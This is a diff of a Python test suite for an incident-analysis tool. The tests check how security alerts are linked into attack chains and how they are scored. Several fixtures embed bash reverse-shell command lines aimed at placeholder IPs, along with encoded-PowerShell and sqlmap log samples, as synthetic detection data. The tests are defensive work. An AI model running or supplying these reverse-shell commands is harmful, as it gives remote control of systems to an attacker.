@@ -165,11 +165,16 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
              "event_sig": "dc_logon", "proof_refs": ["auth:dc_1"], "outcome": temporal.OUTCOME_EFFECT, "summary": "DC logon after lockout"},
             {"obs_id": oid_vpn, "kind": "compromise_logon", "subject_typ": "account", "subject_val": "CORP\\bob",
              "target_typ": "host", "target_val": "vpn01.example", "host": "vpn01.example",
-             "source": "vpn · auth", "time_kind": "point", "t0": t0 + 310.0, "t1": t0 + 310.0,
+             "source": "vpn · auth", "time_kind": "point", "t0": t0 + 420.0, "t1": t0 + 420.0,
              "event_sig": "vpn_logon", "proof_refs": ["auth:vpn_1"], "outcome": temporal.OUTCOME_EFFECT, "summary": "VPN logon after lockout"},
         ]
         ev_model = {
-            "anchor_id": oid_dc, "observations": obs, "aliases": [], "links": [],
+            "anchor_id": oid_dc, "observations": obs, "aliases": [],
+            "links": [
+                {"link_id": "L_DC_VPN", "from_obs": oid_dc, "to_obs": oid_vpn,
+                 "edge_kind": "precedes", "scope_kind": "credential", "shared_entity": "account:corp\\bob",
+                 "reason": "same-account follow-on", "t0": t0 + 420.0, "t1": t0 + 420.0},
+            ],
             "inference": {"hypotheses": {}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
         }
         out = behaviour.build_behaviour_and_hypotheses(ed, {}, {"steps": [], "context": [], "creds": []}, ev_model, {})
@@ -306,7 +311,12 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
                  "source": "sysmon · xml", "time_kind": "point", "t0": t0 + 120.0, "t1": t0 + 120.0,
                  "proof_refs": ["hit:2"], "outcome": temporal.OUTCOME_EFFECT, "summary": "Process created"},
             ],
-            "aliases": [], "links": [],
+            "aliases": [],
+            "links": [
+                {"link_id": "L_O1_O2", "from_obs": "O1", "to_obs": "O2",
+                 "edge_kind": "enables", "scope_kind": "host", "shared_entity": "host:web01.example",
+                 "reason": "host pivot", "t0": t0 + 120.0, "t1": t0 + 120.0},
+            ],
             "inference": {"hypotheses": {"O2": {"status": "confirmed", "hop_count": 1}}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
         }
         res_s = behaviour.build_behaviour_and_hypotheses(ed, {}, {"steps": [], "context": [], "creds": []}, ev_strong, {})
@@ -882,24 +892,25 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
 
         t0 = 1700130000.0
         with con:
-            # 5 distinct high-severity effect episodes across 5 distinct sources/hosts
+            # 5 distinct high-severity effect episodes across 5 distinct sources chained via real Stage C
+            # `enables` hops on host srv01.example (20 minutes apart -> 5 distinct episodes E1..E5)
             for i in range(1, 6):
                 run_i = f"seeds/01_b3/raw/os{i}__audit"
                 con.execute("INSERT INTO anom_run VALUES (?, ?, 'audit')", (run_i, f"os{i}"))
                 con.execute(
                     "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
-                    (f"b3_{i}".encode(), run_i, t0 + i * 600.0, f"os{i}", "audit", f"srv0{i}.example", "unix.revshell",
-                     f'type=EXECVE msg=audit({t0 + i * 600.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.50/444{i} 0>&1"'),
+                    (f"b3_{i}".encode(), run_i, t0 + i * 1200.0, f"os{i}", "audit", "srv01.example", "unix.revshell",
+                     f'type=EXECVE msg=audit({t0 + i * 1200.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.50/444{i} 0>&1"'),
                 )
             # Plus 1 unrelated low-severity probing/info episode (must NOT be cited as an effect episode!)
             run_u = "seeds/01_b3/raw/webu__access"
             con.execute("INSERT INTO anom_run VALUES (?, 'webu', 'access')", (run_u,))
             con.execute(
                 "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
-                (b"b3_probe", run_u, t0 + 5000.0, "webu", "access", "probe01.example", "web.scan",
+                (b"b3_probe", run_u, t0 + 9000.0, "webu", "access", "probe01.example", "web.scan",
                  '198.51.100.50 - - [x] "GET /wp-login.php HTTP/1.1" 404 120 "-" "sqlmap/1.7"'),
             )
-            con.execute("INSERT INTO pt VALUES (?, '', 6, ?, ?)", ("seeds/01_b3/raw/os1__audit", t0, t0 + 5000.0))
+            con.execute("INSERT INTO pt VALUES (?, '', 6, ?, ?)", ("seeds/01_b3/raw/os1__audit", t0, t0 + 9000.0))
         con.close()
 
         res, model, _, _ = incident.prepare(ed)
@@ -907,7 +918,7 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
         snap = workspace.read(ed)
         ro = behaviour.read_behaviour_ro(dbp)
         probe_eps = {e["id"] for e in (snap.get("episodes") or ()) if "probe01.example" in (e.get("hosts") or ())}
-        eff_eps = {e["id"] for e in (snap.get("episodes") or ()) if any(h.startswith("srv0") for h in (e.get("hosts") or ()))}
+        eff_eps = {e["id"] for e in (snap.get("episodes") or ()) if "srv01.example" in (e.get("hosts") or ())}
         self.assertEqual(len(eff_eps), 5, f"expected 5 distinct effect episodes, got {eff_eps}")
 
         comp_exp = next(e for e in ro["explanations"] if e["kind"] == "compromise")
@@ -1374,13 +1385,13 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
             con.execute("INSERT INTO anom_run VALUES (?, 'os2', 'sysmon')", ("seeds/01_a/raw/os2__sysmon",))
             con.execute(
                 "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
-                (b"lnk_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
-                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.83/4441 0>&1" user=CORP\\actor_b'),
+                (b"lnk_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", "srv01.example", "win.encoded_ps",
+                 'EventCode=1 User=CORP\\actor_b Computer=srv01.example Image=powershell.exe CommandLine="powershell -enc SQBFAFgA"'),
             )
             con.execute(
                 "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
-                (b"lnk_2", "seeds/01_a/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", "srv02.example", "unix.revshell",
-                 f'type=EXECVE msg=audit({t0 + 120.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.84/4442 0>&1" user=CORP\\actor_b'),
+                (b"lnk_2", "seeds/01_a/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", "srv02.example", "win.encoded_ps",
+                 'EventCode=1 User=CORP\\actor_b Computer=srv02.example Image=powershell.exe CommandLine="powershell -enc SQBFAFgA"'),
             )
             con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os1__audit", t0, t0))
             con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os2__sysmon", t0 + 120.0, t0 + 120.0))
@@ -1661,8 +1672,8 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
             )
             con.execute(
                 "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
-                (b"rc_exec", "seeds/01_c/raw/os__audit", t0 + 420.0, "os", "audit", "app07.example", "unix.revshell",
-                 f'type=EXECVE msg=audit({t0 + 420.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.94/4444 0>&1" user=CORP\\user_comp'),
+                (b"rc_exec", "seeds/01_c/raw/os__audit", t0 + 420.0, "os", "audit", "app07.example", "win.encoded_ps",
+                 'EventCode=1 User=CORP\\user_comp Computer=app07.example Image=powershell.exe CommandLine="powershell -enc SQBFAFgA"'),
             )
             con.execute("INSERT INTO pt VALUES (?, '', 4, ?, ?)", ("seeds/01_c/raw/win__sec", t0 - 3600.0, t0 + 300.0))
             con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_c/raw/os__audit", t0 + 420.0, t0 + 420.0))
@@ -1954,8 +1965,9 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
         self.assertEqual(unrel_exps[0]["independent_sources"], 1)
 
     def test_28_1894k_non_hub_shared_ip_control_links_into_one_confirmed_chain(self):
-        """18.94 (1k): Control — exact same setup as (j), except the shared IP has only 2 prior neighbours
-        (< HUB_MIN_PRIOR_NEIGHBOURS = 8), so it MUST link into ONE chain with 2 sources and Confirmed."""
+        """18.94 (1k): Control — non-hub host (only 2 prior neighbours < HUB_MIN_PRIOR_NEIGHBOURS = 8)
+        with a genuine eligible Stage C `enables` hop across two sourcetypes MUST link into ONE chain
+        with 2 sources and Confirmed."""
         from voyager import mapper_store
         from voyager.analyzers import anomalies as anom_mod, incident
         from voyager.analyzers.auth import store as auth_store
@@ -1967,7 +1979,7 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
         ed = inv / "entities"
         ed.mkdir(parents=True)
         (inv / "investigation.json").write_text('{"slug":"nonhub_lnk","name":"NonHub Link"}', encoding="utf-8")
-        (ed / "case.json").write_text('{"seeds":[{"value":"srv01.example"},{"value":"srv02.example"}]}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"hop01.example"}]}', encoding="utf-8")
         dbp = ed / "mapper.db"
         con = sqlite3.connect(dbp)
         con.executescript(mapper_store.SCHEMA)
@@ -1976,36 +1988,36 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
 
         t0 = 1700305000.0
         b0 = int(t0 // 60) * 60
-        shared_ip = "198.51.100.98"
+        shared_host = "hop01.example"
         with con:
             # Only 2 prior neighbours (< 8) -> NOT shared infrastructure
             for i in range(2):
                 con.execute(
                     "INSERT INTO co_bin VALUES (?, ?, 'seeds/01_a/raw/net__c2', '', ?, 2)",
-                    (shared_ip, f"peer{i:02d}.example", b0 - 3600 + i * 60),
+                    (shared_host, f"peer{i:02d}.example", b0 - 3600 + i * 60),
                 )
             con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_a/raw/os1__audit",))
             con.execute("INSERT INTO anom_run VALUES (?, 'os2', 'sysmon')", ("seeds/02_b/raw/os2__sysmon",))
             con.execute(
                 "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
-                (b"nh_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
-                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/{shared_ip}/4441 0>&1"'),
+                (b"nh_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", shared_host, "unix.revshell",
+                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.98/4441 0>&1"'),
             )
             con.execute(
                 "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
-                (b"nh_2", "seeds/02_b/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", "srv02.example", "unix.revshell",
-                 f'type=EXECVE msg=audit({t0 + 120.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/{shared_ip}/4442 0>&1"'),
+                (b"nh_2", "seeds/02_b/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", shared_host, "win.encoded_ps",
+                 f'EventCode=1 Computer={shared_host} Image=powershell.exe CommandLine="powershell -enc SQBFAFgA"'),
             )
             con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os1__audit", t0, t0))
             con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/02_b/raw/os2__sysmon", t0 + 120.0, t0 + 120.0))
         con.close()
 
         res, model, _, _ = incident.prepare(ed)
-        workspace.save(ed, res, model, title="Non-Hub Shared IP")
+        workspace.save(ed, res, model, title="Non-Hub Shared Host")
         snap = workspace.read(ed)
         beh = snap.get("behaviour") or {}
         lead = beh.get("lead") or {}
-        self.assertEqual(lead.get("independent_sources"), 2, f"non-hub shared IP must link into 1 chain with 2 sources: {lead}")
+        self.assertEqual(lead.get("independent_sources"), 2, f"non-hub eligible hop must link into 1 chain with 2 sources: {lead}")
         self.assertEqual(lead.get("confidence"), "strong")
         self.assertTrue(str(lead.get("title") or "").lower().startswith("confirmed"))
         self.assertEqual(beh.get("unrelated") or [], [])
@@ -2540,6 +2552,384 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
             encoding="utf-8",
         )
         self.assertFalse(wb._report_is_valid_current(inv_v65, incident.REPORT_VERSION))
+
+    def test_35_1896r_rejected_stage_c_hop_keeps_effects_separate_and_unrelated(self):
+        """18.96 (r): Two effects across two sourcetypes connected only by a hop that Stage C rejects
+        (ambiguous clock overlap OR revoked across a password reset) MUST stay separate chains,
+        never Confirmed/strong, with the second surfaced as unrelated."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "rej_hop"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"rej_hop","name":"Rejected Hop"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"CORP\\\\actor_r"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700360000.0
+        # Cross-source clock overlap: os1/audit at t0 and win/sysmon at t0 + 10s (within 30s+30s cross-source skew -> ambiguous!)
+        # AND same account CORP\actor_r on both, sharing host srv01.example so Stage C emits a link that hop_status rejects as 'ambiguous'!
+        with con:
+            con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_r/raw/os1__audit",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'win', 'sysmon')", ("seeds/01_r/raw/win__sysmon",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"rej_1", "seeds/01_r/raw/os1__audit", t0, "os1", "audit", "srv01.example", "win.encoded_ps",
+                 'EventCode=1 User=CORP\\actor_r Computer=srv01.example Image=powershell.exe CommandLine="powershell -enc SQBFAFgA"'),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"rej_2", "seeds/01_r/raw/win__sysmon", t0 + 10.0, "win", "sysmon", "srv01.example", "win.encoded_ps",
+                 'EventCode=1 User=CORP\\actor_r Computer=srv01.example Image=powershell.exe CommandLine="powershell -enc SQBFAFgA"'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_r/raw/os1__audit", t0, t0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_r/raw/win__sysmon", t0 + 10.0, t0 + 10.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Rejected Hop")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        lead = beh.get("lead") or {}
+        self.assertEqual(lead.get("independent_sources"), 1,
+                         f"ambiguous cross-source hop rejected by Stage C must NOT merge into 2 sources: {lead}")
+        self.assertNotEqual(lead.get("confidence"), "strong",
+                            f"rejected-hop single-source chain must NOT be strong: {lead}")
+        self.assertFalse(str(lead.get("title") or "").lower().startswith("confirmed"),
+                         f"rejected-hop chain must NOT be Confirmed: {lead}")
+        unrelated = beh.get("unrelated") or []
+        self.assertGreaterEqual(len(unrelated), 1, f"second effect after rejected hop must appear as unrelated: {beh}")
+        ro = behaviour.read_behaviour_ro(dbp)
+        unrel_exps = [e for e in ro["explanations"] if e["kind"] == "unrelated"]
+        self.assertGreaterEqual(len(unrel_exps), 1)
+
+    def test_36_1896s_shared_host_with_unknown_time_never_merges(self):
+        """18.96 (s): Two effects sharing a host across two sourcetypes, with unknown time on one,
+        MUST NOT merge into one chain."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "unk_time"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"unk_time","name":"Unknown Time"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"srv01.example"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700365000.0
+        with con:
+            con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_s/raw/os1__audit",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'win', 'sysmon')", ("seeds/01_s/raw/win__sysmon",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"unk_1", "seeds/01_s/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.71/4441 0>&1"'),
+            )
+            # Second effect on the SAME host srv01.example from another sourcetype with UNKNOWN timestamp (t = NULL)!
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"unk_2", "seeds/01_s/raw/win__sysmon", None, "win", "sysmon", "srv01.example", "win.encoded_ps",
+                 'EventCode=1 Computer=srv01.example Image=powershell.exe CommandLine="powershell -enc SQBFAFgA"'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_s/raw/os1__audit", t0, t0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Unknown Time")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        lead = beh.get("lead") or {}
+        self.assertEqual(lead.get("independent_sources"), 1,
+                         f"shared host with unknown time on one effect must NOT merge into 2 sources: {lead}")
+        self.assertNotEqual(lead.get("confidence"), "strong")
+        self.assertFalse(str(lead.get("title") or "").lower().startswith("confirmed"))
+        unrelated = beh.get("unrelated") or []
+        self.assertGreaterEqual(len(unrelated), 1, f"untimed second effect must stay separate as unrelated: {beh}")
+
+    def test_37_1896t_future_hub_compromise_never_merges_earlier_effects(self):
+        """18.96 (t): A hub compromised ONLY AFTER two earlier independent effects that touch it
+        MUST NOT merge those earlier effects into one chain; and `temporal.hop_status` enforces
+        `t_comp <= u_t` (rejecting hops before the hub's compromise, accepting only at or after)."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, temporal, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "fut_hub"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"fut_hub","name":"Future Hub"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"198.51.100.72"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700370000.0
+        b0 = int(t0 // 60) * 60
+        hub_ip = "198.51.100.72"
+        with con:
+            # Shared hub has 10 distinct prior neighbours (>= HUB_MIN_PRIOR_NEIGHBOURS = 8) strictly before t0
+            for i in range(10):
+                con.execute(
+                    "INSERT INTO co_bin VALUES (?, ?, 'seeds/01_h/raw/net__hub', '', ?, 5)",
+                    (hub_ip, f"peer{i:02d}.example", b0 - 3600 + i * 60),
+                )
+            con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_h/raw/os1__audit",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'os2', 'sysmon')", ("seeds/01_h/raw/os2__sysmon",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'os3', 'edr')", ("seeds/01_h/raw/os3__edr",))
+            # Two EARLIER independent effects on separate hosts touching the shared hub (NOT compromising the hub!)
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"fh_1", "seeds/01_h/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/{hub_ip}/4441 0>&1"'),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"fh_2", "seeds/01_h/raw/os2__sysmon", t0 + 180.0, "os2", "sysmon", "srv02.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0 + 180.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/{hub_ip}/4442 0>&1"'),
+            )
+            # Hub ITSELF is compromised ONLY LATER at t0 + 3600 (1 hour AFTER both earlier effects!)
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"fh_later", "seeds/01_h/raw/os3__edr", t0 + 3600.0, "os3", "edr", hub_ip, "unix.revshell",
+                 f'type=EXECVE msg=audit({t0 + 3600.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.73/4444 0>&1"'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_h/raw/os1__audit", t0, t0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_h/raw/os2__sysmon", t0 + 180.0, t0 + 180.0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_h/raw/os3__edr", t0 + 3600.0, t0 + 3600.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Future Hub")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        lead = beh.get("lead") or {}
+        # Earlier effects (t0, t0+180) MUST NOT merge via a hub compromised only later at t0+3600!
+        self.assertEqual(lead.get("independent_sources"), 1,
+                         f"future hub compromise at t0+3600 must NOT merge earlier independent effects: {beh}")
+        self.assertNotEqual(lead.get("confidence"), "strong")
+        self.assertFalse(str(lead.get("title") or "").lower().startswith("confirmed"))
+        unrelated = beh.get("unrelated") or []
+        self.assertGreaterEqual(len(unrelated), 2,
+                                f"all 3 independent chains (2 earlier + 1 later) must stay separate: {beh}")
+
+        # Direct verification of temporal hub guard (`t_comp <= u_t`) in shared `temporal.hop_status`:
+        obs_h = [
+            {"obs_id": "H_A1", "kind": "logon", "subject_typ": "account", "subject_val": "CORP\\actor_x",
+             "target_typ": "host", "target_val": "hub01.example", "host": "hub01.example",
+             "source": "os1 · audit", "time_kind": "point", "t0": t0, "t1": t0, "outcome": temporal.OUTCOME_EFFECT},
+            {"obs_id": "H_B1", "kind": "execution", "subject_typ": "account", "subject_val": "CORP\\actor_y",
+             "target_typ": "host", "target_val": "hub01.example", "host": "hub01.example",
+             "source": "os2 · sysmon", "time_kind": "point", "t0": t0 + 180.0, "t1": t0 + 180.0, "outcome": temporal.OUTCOME_EFFECT},
+            {"obs_id": "H_COMP", "kind": "execution", "subject_typ": "host", "subject_val": "hub01.example",
+             "target_typ": "host", "target_val": "hub01.example", "host": "hub01.example",
+             "source": "os3 · edr", "time_kind": "point", "t0": t0 + 3600.0, "t1": t0 + 3600.0, "outcome": temporal.OUTCOME_EFFECT},
+            {"obs_id": "H_A2", "kind": "logon", "subject_typ": "account", "subject_val": "CORP\\actor_x",
+             "target_typ": "host", "target_val": "hub01.example", "host": "hub01.example",
+             "source": "os1 · audit", "time_kind": "point", "t0": t0 + 3700.0, "t1": t0 + 3700.0, "outcome": temporal.OUTCOME_EFFECT},
+            {"obs_id": "H_B2", "kind": "execution", "subject_typ": "account", "subject_val": "CORP\\actor_y",
+             "target_typ": "host", "target_val": "hub01.example", "host": "hub01.example",
+             "source": "os2 · sysmon", "time_kind": "point", "t0": t0 + 3820.0, "t1": t0 + 3820.0, "outcome": temporal.OUTCOME_EFFECT},
+        ]
+        ctx_h = temporal.build_hop_context(obs_h, shared_infra={"host:hub01.example"})
+        lk_early = {"from_obs": "H_A1", "to_obs": "H_B1", "edge_kind": "enables", "scope_kind": "host", "shared_entity": "host:hub01.example"}
+        lk_after = {"from_obs": "H_A2", "to_obs": "H_B2", "edge_kind": "enables", "scope_kind": "host", "shared_entity": "host:hub01.example"}
+        st_early, _ = temporal.hop_status(obs_h[0], obs_h[1], lk_early, ctx_h)
+        st_after, t_after = temporal.hop_status(obs_h[3], obs_h[4], lk_after, ctx_h)
+        self.assertEqual(st_early, "before", f"hub compromised only later at t0+3600 must reject earlier hop at t0: {st_early}")
+        self.assertEqual(st_after, "ok", f"hub already compromised at t0+3600 must accept hop at t0+3700: {st_after}")
+        self.assertAlmostEqual(t_after, t0 + 3820.0)
+
+    def test_38_1896u_reset_then_new_device_alone_stays_unknown_or_benign_with_anomaly_and_badge(self):
+        """18.96 (u): Password reset followed by logon from a NEW host/address ALONE (no linked independent
+        effect from another source): NO compromise, recovery stays credible (verdict benign or Unknown with
+        separating fact), the novel host/address is shown as a supporting anomaly, and Stage C badge stays."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "rst_newdev"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"rst_newdev","name":"Reset New Dev"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"CORP\\\\user_u"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700375000.0
+        rows = [
+            (t0 - 3600.0, "ru2_pre", {
+                "t": t0 - 3600.0, "sourcetype": "XmlWinEventLog:Security", "host": "wkstn01.example",
+                "target_host": "wkstn01.example", "kind": "logon", "account": "CORP\\user_u",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.91", "src_ip": "198.51.100.91", "src_host": "", "os_user": "",
+                "via": "Kerberos", "logon_id": "0x501", "raw": "",
+            }),
+            (t0 + 60.0, "ru2_rst", {
+                "t": t0 + 60.0, "sourcetype": "XmlWinEventLog:Security", "host": "dc01.example",
+                "target_host": "dc01.example", "kind": "account", "account": "CORP\\user_u",
+                "target": "CORP", "code": "4724 0x0", "result": "success", "meaning": "password reset",
+                "ip": "", "src_ip": "", "src_host": "", "os_user": "", "via": "", "logon_id": "", "raw": "",
+            }),
+            (t0 + 300.0, "ru2_post_new", {
+                "t": t0 + 300.0, "sourcetype": "XmlWinEventLog:Security", "host": "laptop99.example",
+                "target_host": "laptop99.example", "kind": "logon", "account": "CORP\\user_u",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.95", "src_ip": "198.51.100.95", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "0x502", "raw": "",
+            }),
+        ]
+        blob = zlib.compress("\n".join(json.dumps([t, k, e]) for t, k, e in rows).encode("utf-8"))
+        with con:
+            con.execute("INSERT INTO auth_block (run, tmin, tmax, n, data) VALUES (?, ?, ?, ?, ?)",
+                        ("seeds/01_u/raw/win__sec", t0 - 3600.0, t0 + 300.0, len(rows), blob))
+            con.execute("INSERT INTO anom_run VALUES (?, 'app', 'log')", ("seeds/01_u/raw/app__log",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"ru2_cred", "seeds/01_u/raw/app__log", t0, "app", "log", "wkstn01.example", "leak.secret",
+                 "user=CORP\\user_u password=NewDevPass99! host=wkstn01.example"),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 4, ?, ?)", ("seeds/01_u/raw/win__sec", t0 - 3600.0, t0 + 300.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Reset New Device Alone")
+        snap = workspace.read(ed)
+        # Stage C badge MUST be kept!
+        self.assertTrue(
+            ((snap.get("assessment") or {}).get("chains") or {}).get("post_reset_alerts"),
+            "Stage C post-reset alert/badge MUST stay intact!",
+        )
+        beh = snap.get("behaviour") or {}
+        self.assertIn(beh.get("verdict"), ("unknown", "benign"),
+                      f"reset + new device alone must NOT lead as compromise: {beh}")
+        ro = behaviour.read_behaviour_ro(dbp)
